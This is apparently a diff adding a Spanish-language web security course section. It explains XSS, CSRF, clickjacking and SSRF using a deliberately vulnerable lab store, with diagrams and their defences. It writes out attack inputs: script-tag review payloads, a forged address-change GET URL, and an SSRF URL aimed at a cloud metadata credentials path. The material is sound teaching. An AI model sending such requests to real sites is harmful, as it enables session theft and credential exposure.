+<section><h2>XSS almacenado, reflejado y en el DOM, y lo que un atacante hace con él</h2><div class="prose"><p>El <b>XSS</b> (<i>cross-site scripting</i>, CWE-79) es la inyección donde el intérprete es <b>el navegador de otra persona</b>. El atacante consigue que la tienda entregue, dentro de una página, texto que el navegador lee como HTML o JavaScript, y ese código corre con el <b>origen</b> de la tienda: puede hacer lo que el usuario puede hacer en ella. Hay tres tipos, según de dónde viene el texto.</p><p><b>Almacenado</b> (<i>stored</i>): el texto se guarda en la base y lo reciben todos los que abran la página. Es la F2 de la tienda: las reseñas de <code>/producto/SKU-00088</code> se imprimen sin codificar (<code>&lt;li&gt;&lt;b&gt;…&lt;/b&gt;: {texto}&lt;/li&gt;</code>), de modo que una reseña con una etiqueta <code>&lt;script&gt;</code> llega entera al navegador de cada cliente que mire el parlante. <b>Reflejado</b> (<i>reflected</i>): el texto viaja en la petición y vuelve en la respuesta, sin guardarse; el atacante necesita que la víctima abra un enlace que lo lleve. En la tienda, <code>/buscar</code> imprime <code>Resultados para: {q}</code> sin codificar, y con <code>q=&lt;script&gt;…&lt;/script&gt;</code> el navegador lo lee como código. <b>En el DOM</b> (<i>Document Object Model</i>, el árbol de elementos de la página): la falla no está en el servidor sino en el JavaScript de la página, que toma algo de la URL (<code>location.hash</code>) y lo escribe con <code>innerHTML</code>. La tienda del curso no tiene un caso, pero Juice Shop tiene el suyo (su reto «DOM XSS», de una estrella).</p><p>¿Qué consigue el atacante? La lista es más larga de lo que parece: <b>leer la cookie</b> de sesión si no tiene <code>HttpOnly</code> (F2 la deja sin esa marca, como se ve en el <code>Set-Cookie: sesion=MTA0Mg==; Path=/</code>), <b>actuar como la víctima</b> desde su propia página (cambiar su dirección, publicar reseñas, comprar), <b>robar lo que ella escribe</b> con un formulario falso incrustado, o <b>propagarse</b>. En octubre de 2005 un gusano de XSS almacenado, el de Samy Kamkar, añadió a Samy como amigo y copió su propio código en el perfil de cada visitante: según el propio autor, superó el millón de perfiles en menos de 20 horas y MySpace tuvo que desconectar el sitio para limpiarlo.</p></div><figure class="fig fig-flujo" id="07-diagrama-3"><div class="lienzo"><svg viewBox="0 0 900 540" style="min-width:760px" role="img" aria-label="XSS almacenado en las reseñas de la tienda del curso. Paso 1: el atacante, con una cuenta propia, publica una reseña que contiene una etiqueta script. Paso 2: la tienda la guarda en la base sin codificar. Paso 3: Renata abre la página del producto SKU-00088. Paso 4: la tienda arma la página con la reseña tal cual. Paso 5: el navegador de Renata lee la etiqueta como código y lo ejecuta con el origen de la tienda. Paso 6: ese código puede leer document.cookie, porque la cookie sesion no tiene HttpOnly, y enviarla al atacante. Con HttpOnly la cookie no se puede leer desde el código; con una política de seguridad de contenido script-src none el navegador ni siquiera ejecuta el código; con codificación de la salida la etiqueta se muestra como texto." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f73-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f73-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f73-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f73-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="22" class="t t-xs t-b t-m" text-anchor="start">F2 · XSS ALMACENADO EN /producto/SKU-00088</text>
+<rect x="10" y="40" width="160" height="30" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="90.0" y="60" class="t t-s t-b" text-anchor="middle">Atacante</text>
+<line x1="90" y1="74" x2="90" y2="330" class="vida"/>
+<rect x="250" y="40" width="160" height="30" rx="6" class="caja"/>
+<text x="330.0" y="60" class="t t-s t-b" text-anchor="middle">Tienda + base</text>
+<line x1="330" y1="74" x2="330" y2="330" class="vida"/>
+<rect x="530" y="40" width="160" height="30" rx="6" class="caja" style="fill:var(--accent-soft);stroke:var(--accent);stroke-width:1.5"/>
+<text x="610.0" y="60" class="t t-s t-b" text-anchor="middle">Navegador de Renata</text>
+<line x1="610" y1="74" x2="610" y2="330" class="vida"/>
+<circle cx="150" cy="108" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="150" y="112" class="t t-s t-b" text-anchor="middle">1</text>
+<line x1="92" y1="116" x2="328" y2="116" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f73-w)"/>
+<text x="210" y="106" class="t t-s t-mono" text-anchor="middle">POST reseña: &lt;script&gt;…&lt;/script&gt;</text>
+<circle cx="380" cy="150" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="380" y="154" class="t t-s t-b" text-anchor="middle">2</text>
+<text x="342" y="160" class="t t-xs t-m" text-anchor="start">guarda el texto tal cual</text>
+<circle cx="520" cy="190" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="520" y="194" class="t t-s t-b" text-anchor="middle">3</text>
+<line x1="608" y1="198" x2="332" y2="198" style="stroke:var(--accent);stroke-width:1.8" marker-end="url(#f73-a)"/>
+<text x="470" y="188" class="t t-s" text-anchor="middle">GET /producto/SKU-00088</text>
+<circle cx="380" cy="232" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="380" y="236" class="t t-s t-b" text-anchor="middle">4</text>
+<line x1="332" y1="244" x2="608" y2="244" style="stroke:var(--muted);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f73-m)"/>
+<text x="470" y="234" class="t t-s" text-anchor="middle">HTML con la reseña sin codificar</text>
+<circle cx="660" cy="280" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="660" y="284" class="t t-s t-b" text-anchor="middle">5</text>
+<text x="672" y="284" class="t t-xs" text-anchor="start">ejecuta el script con</text>
+<text x="672" y="297" class="t t-xs" text-anchor="start">el origen de la tienda</text>
+<circle cx="660" cy="322" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="660" y="326" class="t t-s t-b" text-anchor="middle">6</text>
+<line x1="612" y1="322" x2="92" y2="322" style="stroke:var(--warm);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f73-w)"/>
+<text x="350" y="340" class="t t-s" text-anchor="middle" style="fill:var(--warm)">document.cookie → sesion=MTA0Mg==</text>
+<rect x="20" y="365" width="270" height="160" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="34" y="388" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">HttpOnly en la cookie</text>
+<text x="34" y="408" class="t t-xs" text-anchor="start">El script corre, pero document.cookie</text>
+<text x="34" y="422" class="t t-xs" text-anchor="start">no incluye la cookie de sesión.</text>
+<text x="34" y="436" class="t t-xs" text-anchor="start">Aun así puede actuar como Renata</text>
+<text x="34" y="450" class="t t-xs" text-anchor="start">desde la página (pedidos, dirección).</text>
+<rect x="315" y="365" width="270" height="160" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="329" y="388" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">CSP: script-src &#x27;none&#x27;</text>
+<text x="329" y="408" class="t t-xs" text-anchor="start">El navegador se niega a ejecutar</text>
+<text x="329" y="422" class="t t-xs" text-anchor="start">cualquier script de la página.</text>
+<text x="329" y="436" class="t t-xs" text-anchor="start">Es la red de seguridad si se</text>
+<text x="329" y="450" class="t t-xs" text-anchor="start">escapa una codificación.</text>
+<rect x="610" y="365" width="270" height="160" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="624" y="388" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">Codificar la salida</text>
+<text x="624" y="408" class="t t-xs" text-anchor="start">&lt; pasa a &amp;lt; y &gt; a &amp;gt;:</text>
+<text x="624" y="422" class="t t-xs" text-anchor="start">la reseña se ve como texto.</text>
+<text x="624" y="436" class="t t-xs" text-anchor="start">Es la corrección de raíz y la que</text>
+<text x="624" y="450" class="t t-xs" text-anchor="start">usa tienda_lab.py --segura.</text>
+</svg></div><figcaption><b>F2 de punta a punta.</b> (1) El atacante publica una reseña con una etiqueta <code>script</code>. (2) La tienda la guarda tal cual. (3) Renata abre el producto. (4) La tienda arma la página con la reseña sin codificar. (5) El navegador la lee como código y la ejecuta con el origen de la tienda. (6) El código lee <code>document.cookie</code> y la envía al atacante. Abajo, tres defensas independientes: <code>HttpOnly</code>, una política de seguridad de contenido y la codificación de la salida.</figcaption></figure><div class="prose"><p>Tres defensas, y conviene entender por qué se necesitan las tres. La <b>codificación de la salida según el contexto</b> (<i>output encoding</i>) es la corrección de raíz: antes de escribir un texto del usuario dentro de HTML se cambia <code>&lt;</code> por <code>&amp;lt;</code>, <code>&gt;</code> por <code>&amp;gt;</code> y las comillas por sus entidades, y el navegador lo dibuja como texto. «Según el contexto» importa: dentro de un atributo, dentro de un bloque de JavaScript o dentro de una URL las reglas son distintas, y por eso se usan las bibliotecas de las plantillas (que codifican por omisión) en vez de escribirlas a mano. <code>tienda_lab.py --segura</code> usa <code>html.escape</code> en cada salida. La <b>cookie con <code>HttpOnly</code></b> impide que el JavaScript la lea: el script del atacante puede correr, pero <code>document.cookie</code> no la incluye. No impide que actúe como la víctima desde la página: es una defensa parcial. Y la <b>política de seguridad de contenido</b> (<i>Content Security Policy</i>, CSP) es una cabecera con la que el servidor le dice al navegador de dónde puede cargar y ejecutar código. Con <code>Content-Security-Policy: default-src 'self'; script-src 'none'</code>, que es la que manda el modo seguro, el navegador <b>no ejecuta ningún script</b> de la página aunque se haya colado una etiqueta. Es una red de seguridad, no una corrección. Su documentación está en <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP" target="_blank" rel="noopener">MDN</a>.</p></div><div class="lab" id="07-lab-3"><div class="lab-title"><span class="tag">Laboratorio</span><h3>XSS en las reseñas de la tienda: mira el DOM, la cookie que se lleva el atacante y cómo la detiene una política de seguridad de contenido</h3></div><p class="hint">Con la reseña de ataque por defecto, el DOM tiene un elemento <code>script</code> en naranja y el panel 3 muestra la petición que saldría hacia el atacante con <code>sesion=MTA0Mg==</code>. Activa una defensa a la vez: «Codificar la salida» convierte la etiqueta en texto y el DOM ya no tiene el elemento; «Cookie con HttpOnly» deja el script corriendo pero con <code>document.cookie</code> vacío; «CSP» tacha el script y lo impide. Prueba la reseña que no lee la cookie: HttpOnly no la detiene. Nada de lo que escribes se ejecuta: la página dibuja un árbol a partir de tu texto.</p><style>
+[id="07-lab-3"] .c7l3-caja{border:1px solid var(--line);border-radius:10px;background:var(--card);padding:10px 12px;min-width:0}
+[id="07-lab-3"] .c7l3-rot{font:700 .7rem var(--f-display);letter-spacing:.1em;text-transform:uppercase;color:var(--muted);display:block;margin:0 0 6px}
+[id="07-lab-3"] .c7l3-pan{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,300px),1fr));gap:12px;align-items:start;margin-top:12px}
+[id="07-lab-3"] .c7l3-in{width:100%;font:500 .86rem var(--f-mono);padding:6px 8px;border:1px solid var(--line);border-radius:6px;background:var(--card);color:var(--ink);box-sizing:border-box;min-height:4.2em}
+[id="07-lab-3"] .c7l3-pre{font:500 .78rem var(--f-mono);margin:0;white-space:pre-wrap;overflow-wrap:anywhere}
+[id="07-lab-3"] .c7l3-dom{list-style:none;margin:0;padding:0;font:500 .78rem var(--f-mono)}
+[id="07-lab-3"] .c7l3-dom ul{list-style:none;margin:0;padding-left:16px;border-left:1px dashed var(--line)}
+[id="07-lab-3"] .c7l3-dom li{padding:1px 0;overflow-wrap:anywhere}
+[id="07-lab-3"] .c7l3-dom .el{color:var(--accent);font-weight:700}
+[id="07-lab-3"] .c7l3-dom .tx{color:var(--ink)}
+[id="07-lab-3"] .c7l3-dom .act{color:var(--warm);font-weight:700;background:var(--warm-soft);border-radius:3px;padding:0 3px}
+[id="07-lab-3"] .c7l3-dom .blq{color:var(--muted);text-decoration:line-through}
+[id="07-lab-3"] .c7l3-ck{font:500 .8rem var(--f-mono);margin:0 0 6px;overflow-wrap:anywhere}
+[id="07-lab-3"] .c7l3-ck b{font-weight:700}
+[id="07-lab-3"] .c7l3-ck .w{color:var(--warm);font-weight:700}
+[id="07-lab-3"] .c7l3-ck .g{color:var(--good);font-weight:700}
+</style>
+<div class="opciones">
+  <label>Reseña de ejemplo
+    <select id="c7l3-pre"></select>
+  </label>
+  <label>Lo que escribe el atacante como reseña (se muestra como texto, no se ejecuta)
+    <textarea id="c7l3-txt" class="c7l3-in" spellcheck="false" rows="3"></textarea>
+  </label>
+</div>
+<div class="btns" role="group" aria-label="Defensas activas">
+  <button type="button" id="c7l3-d1" aria-pressed="false">Codificar la salida</button>
+  <button type="button" id="c7l3-d2" aria-pressed="false">Cookie con HttpOnly</button>
+  <button type="button" id="c7l3-d3" aria-pressed="false">CSP: script-src 'none'</button>
+  <button type="button" id="c7l3-rs">Reiniciar</button>
+</div>
+<div class="c7l3-pan">
+  <div class="c7l3-caja"><span class="c7l3-rot">1 · El HTML que envía la tienda (como texto)</span><p class="c7l3-pre" id="c7l3-html"></p></div>
+  <div class="c7l3-caja"><span class="c7l3-rot">2 · El DOM que arma el navegador de Renata</span><ul class="c7l3-dom" id="c7l3-dom"></ul></div>
+  <div class="c7l3-caja"><span class="c7l3-rot">3 · Lo que el código del atacante alcanza</span><div id="c7l3-ck"></div></div>
+</div>
+<div class="readout texto" id="c7l3-out" aria-live="polite"><span>Cargando…</span></div>
+<p class="hint">Nada de lo que escribes se ejecuta ni se inserta como HTML: la página solo lo analiza con un lector propio y dibuja el árbol y los resultados con texto. La cookie de Renata es <code>sesion=MTA0Mg==</code> (el id 1042 en base64) y el destino <code>recolector.example</code> es un dominio inventado.</p></div></section>
+<section><h2>CSRF y <i>clickjacking</i></h2><div class="prose"><p>El <b>CSRF</b> (<i>cross-site request forgery</i>, falsificación de petición entre sitios, CWE-352) no inyecta nada en la tienda: aprovecha que el navegador <b>adjunta solo las cookies</b> a toda petición dirigida a un sitio, venga de donde venga. En la F3, la tienda cambia la dirección de envío con un GET sin ningún token: <code>/cuenta/direccion?nueva=…</code>. Si Renata tiene la sesión abierta y visita una página del atacante que, sin que ella lo note, hace que su navegador pida esa URL (con una imagen, por ejemplo), la petición viaja con su cookie, la tienda no puede distinguirla de una legítima y el próximo pedido llega a la dirección del atacante.</p></div><figure class="fig fig-flujo" id="07-diagrama-4"><div class="lienzo"><svg viewBox="0 0 900 500" style="min-width:760px" role="img" aria-label="CSRF contra la dirección de envío de la tienda del curso. Renata tiene la sesión abierta en la tienda. Paso 1: abre una página del atacante. Paso 2: esa página hace que el navegador pida GET /cuenta/direccion?nueva=Calle del Atacante 1 a la tienda. Paso 3: el navegador adjunta la cookie de sesión de Renata porque la petición va al dominio de la tienda. Paso 4: la tienda no puede distinguir esa petición de una hecha por Renata y cambia la dirección. Defensas: un token CSRF en un formulario POST que el atacante no puede adivinar, la cookie con SameSite Strict o Lax, y no cambiar el estado con un GET." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f74-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f74-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f74-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f74-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="22" class="t t-xs t-b t-m" text-anchor="start">F3 · CSRF EN /cuenta/direccion</text>
+<rect x="15" y="40" width="170" height="30" rx="6" class="caja" style="fill:var(--accent-soft);stroke:var(--accent);stroke-width:1.5"/>
+<text x="100.0" y="60" class="t t-s t-b" text-anchor="middle">Navegador de Renata</text>
+<line x1="100" y1="74" x2="100" y2="300" class="vida"/>
+<rect x="315" y="40" width="170" height="30" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="400.0" y="60" class="t t-s t-b" text-anchor="middle">Página del atacante</text>
+<line x1="400" y1="74" x2="400" y2="300" class="vida"/>
+<rect x="635" y="40" width="170" height="30" rx="6" class="caja"/>
+<text x="720.0" y="60" class="t t-s t-b" text-anchor="middle">Tienda</text>
+<line x1="720" y1="74" x2="720" y2="300" class="vida"/>
+<circle cx="150" cy="100" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="150" y="104" class="t t-s t-b" text-anchor="middle">1</text>
+<line x1="102" y1="108" x2="398" y2="108" style="stroke:var(--accent);stroke-width:1.8" marker-end="url(#f74-a)"/>
+<text x="250" y="98" class="t t-s" text-anchor="middle">abre un enlace o una imagen</text>
+<circle cx="350" cy="140" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="350" y="144" class="t t-s t-b" text-anchor="middle">2</text>
+<line x1="398" y1="150" x2="102" y2="150" style="stroke:var(--warm);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f74-w)"/>
+<text x="250" y="140" class="t t-s" text-anchor="middle">la página pide al navegador una URL de la tienda</text>
+<circle cx="150" cy="190" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="150" y="194" class="t t-s t-b" text-anchor="middle">3</text>
+<line x1="102" y1="205" x2="718" y2="205" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f74-w)"/>
+<text x="410" y="195" class="t t-s t-mono" text-anchor="middle">GET /cuenta/direccion?nueva=Calle del Atacante 1</text>
+<text x="410" y="222" class="t t-s" text-anchor="middle" style="fill:var(--warm)">Cookie: sesion=MTA0Mg==  (el navegador la adjunta solo)</text>
+<circle cx="770" cy="255" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="770" y="259" class="t t-s t-b" text-anchor="middle">4</text>
+<text x="780" y="259" class="t t-xs t-mono" text-anchor="end">UPDATE usuarios SET direccion</text>
+<text x="780" y="272" class="t t-xs t-mono" text-anchor="end">= &#x27;Calle del Atacante 1&#x27;</text>
+<text x="20" y="300" class="t t-xs t-m" text-anchor="start">La tienda no puede saber quién escribió la URL: ve una petición válida con la cookie correcta.</text>
+<rect x="20" y="320" width="280" height="165" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="34" y="343" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">Token CSRF (POST + csrf)</text>
+<text x="34" y="363" class="t t-xs" text-anchor="start">Un valor ligado a la sesión que</text>
+<text x="34" y="377" class="t t-xs" text-anchor="start">solo la página real conoce. La</text>
+<text x="34" y="391" class="t t-xs" text-anchor="start">tienda segura responde 403 si</text>
+<text x="34" y="405" class="t t-xs" text-anchor="start">falta o no coincide.</text>
+<rect x="320" y="320" width="280" height="165" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="334" y="343" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">SameSite=Strict</text>
+<text x="334" y="363" class="t t-xs" text-anchor="start">El navegador no adjunta la</text>
+<text x="334" y="377" class="t t-xs" text-anchor="start">cookie si la petición viene de</text>
+<text x="334" y="391" class="t t-xs" text-anchor="start">otro sitio. Lax la deja pasar solo</text>
+<text x="334" y="405" class="t t-xs" text-anchor="start">en navegaciones GET de nivel alto.</text>
+<rect x="620" y="320" width="260" height="165" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="634" y="343" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">Un GET no cambia nada</text>
+<text x="634" y="363" class="t t-xs" text-anchor="start">Los cambios van por POST.</text>
+<text x="634" y="377" class="t t-xs" text-anchor="start">En el modo seguro, GET</text>
+<text x="634" y="391" class="t t-xs" text-anchor="start">/cuenta/direccion da 404.</text>
+</svg></div><figcaption><b>F3 de punta a punta.</b> (1) Renata abre un enlace del atacante. (2) La página le pide a su navegador una URL de la tienda. (3) El navegador la envía con la cookie de sesión de Renata. (4) La tienda ejecuta el cambio. Abajo, las tres defensas: el token CSRF, <code>SameSite</code> y no cambiar el estado con un GET.</figcaption></figure><div class="prose"><p>Las defensas: un <b>token CSRF</b> (<i>anti-CSRF token</i>), un valor secreto ligado a la sesión que el formulario real incluye y que una página ajena no puede conocer (la tienda segura lo calcula a partir de la cookie, lo pone en un campo oculto y responde 403 si falta); mover los cambios a un <b>POST</b>, de modo que una imagen no pueda dispararlos (en el modo seguro, <code>GET /cuenta/direccion</code> da 404); y la marca <b><code>SameSite</code></b> de la cookie (<code>Strict</code> no la adjunta si la petición viene de otro sitio; <code>Lax</code> la adjunta solo en navegaciones de nivel superior con GET). Desde febrero de 2020, Chrome trata las cookies sin <code>SameSite</code> como <code>Lax</code>, con una excepción para el POST inmediato tras iniciar sesión mientras se adaptaba la web; eso reduce muchísimo el CSRF clásico, pero no es una garantía que se deba dejar en manos del navegador del usuario. La <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">hoja de la OWASP sobre CSRF</a> recomienda combinar el token con <code>SameSite</code>.</p><p>El <b>clickjacking</b> (<i>UI redressing</i>) es el primo visual: el atacante carga la tienda en un <code>iframe</code> transparente encima de un botón señuelo («Gana un premio») y la víctima, creyendo pulsar el señuelo, pulsa «Confirmar compra» de la tienda. No roba nada: engaña el clic. La defensa es que la tienda le prohíba al navegador dejarse enmarcar: <code>X-Frame-Options: DENY</code> (que el modo seguro envía) o, hoy, la directiva <code>frame-ancestors</code> de la CSP, que es la que la especificación prefiere.</p></div></section>
+<section><h2>SSRF: el servidor que pide lo que el atacante quiere, hasta los metadatos de la nube</h2><div class="prose"><p>La <b>SSRF</b> (<i>server-side request forgery</i>, CWE-918) pasa cuando el servidor visita una URL que le dio el atacante. La razón por la que importa es la <b>posición</b>: el servidor está dentro de la red interna, donde el atacante no está, y puede ver servicios que nunca se publicaron. En la F4, la función «importar imagen desde una URL» (<code>POST /importar-imagen</code>, campo <code>url</code>) hace <code>urllib.request.urlopen(url)</code> sin mirar el destino y muestra la respuesta. Si la URL es <code>http://127.0.0.1:8081/latest/meta-data/iam/security-credentials/tienda-rol</code>, el servidor se la pide a su propio servicio de metadatos y devuelve las credenciales (aquí, falsas): <code>AccessKeyId: AKIAEJEMPLO0000FALSO</code>.</p><p>Ese servicio imita al de las nubes públicas, que atiende en una dirección especial, <code>169.254.169.254</code>, visible solo desde la máquina virtual, y le entrega a esta las credenciales temporales de su <b>rol</b>. Es el diseño correcto para no guardar claves en el disco, y también es el motivo por el que una SSRF en una nube es tan grave: el atacante obtiene los permisos del servidor.</p></div><figure class="fig fig-flujo" id="07-diagrama-7"><div class="lienzo"><svg viewBox="0 0 900 495" style="min-width:760px" role="img" aria-label="F4, la SSRF, paso a paso. Participantes: el atacante con una cuenta de la tienda, la tienda y el servicio interno de metadatos. Paso 1: el atacante envía POST /importar-imagen con una URL interna. Paso 2: la tienda, dentro de la red, pide esa URL con su cliente HTTP. Paso 3: el servicio interno responde con las credenciales falsas. Paso 4: la tienda se las devuelve al atacante, que las recibe fuera de la red. Una línea punteada marca la frontera entre Internet y la red interna. En el modo seguro solo se acepta la URL de imágenes permitida y el paso 2 no ocurre." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f77-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f77-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f77-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f77-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="22" class="t t-xs t-b t-m" text-anchor="start">F4 · SSRF EN /importar-imagen, PASO A PASO</text>
+<rect x="10" y="40" width="170" height="34" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="95" y="61" class="t t-s t-b" text-anchor="middle">Atacante</text>
+<line x1="95" y1="76" x2="95" y2="396" class="vida"/>
+<rect x="240" y="40" width="170" height="34" rx="6" class="caja"/>
+<text x="325" y="61" class="t t-s t-b" text-anchor="middle">Tienda (servidor)</text>
+<line x1="325" y1="76" x2="325" y2="396" class="vida"/>
+<rect x="470" y="40" width="170" height="34" rx="6" class="caja"/>
+<text x="555" y="61" class="t t-s t-b" text-anchor="middle">Servicio de metadatos</text>
+<line x1="555" y1="76" x2="555" y2="396" class="vida"/>
+<line x1="97" y1="125" x2="323" y2="125" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f77-w)"/>
+<circle cx="113" cy="125" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="113" y="129" class="t t-s t-b" text-anchor="middle">1</text>
+<text x="218.0" y="113" class="t t-s t-mono" text-anchor="middle">POST /importar-imagen</text>
+<text x="218.0" y="144" class="t t-xs" text-anchor="middle">url=http://127.0.0.1:8081/…</text>
+<line x1="327" y1="205" x2="553" y2="205" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f77-w)"/>
+<circle cx="343" cy="205" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="343" y="209" class="t t-s t-b" text-anchor="middle">2</text>
+<text x="448.0" y="193" class="t t-xs t-mono" text-anchor="middle">GET /latest/meta-data/iam/…</text>
+<text x="448.0" y="224" class="t t-xs" text-anchor="middle">la tienda lo pide desde dentro</text>
+<line x1="553" y1="285" x2="327" y2="285" style="stroke:var(--muted);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f77-m)"/>
+<circle cx="537" cy="285" r="10" class="caja" style="fill:var(--card);stroke:var(--muted);stroke-width:1.5"/>
+<text x="537" y="289" class="t t-s t-b" text-anchor="middle">3</text>
+<text x="432.0" y="273" class="t t-xs t-mono" text-anchor="middle">AccessKeyId: AKIAEJEMPLO…</text>
+<text x="432.0" y="304" class="t t-xs" text-anchor="middle">credenciales falsas de ejemplo</text>
+<line x1="323" y1="355" x2="97" y2="355" style="stroke:var(--warm);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f77-w)"/>
+<circle cx="307" cy="355" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="307" y="359" class="t t-s t-b" text-anchor="middle">4</text>
+<text x="202.0" y="343" class="t t-s t-mono" text-anchor="middle">las credenciales</text>
+<text x="202.0" y="374" class="t t-xs" text-anchor="middle">salen hacia el atacante</text>
+<rect x="690" y="103" width="195" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="700" y="120" class="t t-xs t-b" text-anchor="start">ENTRADA</text>
+<text x="700" y="136" class="t t-xs" text-anchor="start">el atacante manda la URL</text>
+<rect x="690" y="183" width="195" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="700" y="200" class="t t-xs t-b" text-anchor="start">SUMIDERO</text>
+<text x="700" y="216" class="t t-xs" text-anchor="start">la tienda la pide por él</text>
+<rect x="690" y="263" width="195" height="44" rx="6" class="caja" style="fill:var(--card);stroke:var(--muted);stroke-width:1.5"/>
+<text x="700" y="280" class="t t-xs t-b" text-anchor="start">CONFIANZA</text>
+<text x="700" y="296" class="t t-xs" text-anchor="start">el servicio no pregunta a quién</text>
+<rect x="690" y="333" width="195" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="700" y="350" class="t t-xs t-b" text-anchor="start">FUGA</text>
+<text x="700" y="366" class="t t-xs" text-anchor="start">las credenciales salen</text>
+
+<rect x="20" y="410" width="860" height="62" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="34" y="434" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">Modo seguro: la tienda solo acepta https://imagenes.tienda.ejemplo.com y responde 400 a todo lo demás.</text>
+<text x="34" y="454" class="t t-s" text-anchor="start">El paso 2 nunca ocurre: la lista de lo permitido corta antes de que la tienda pida nada.</text>
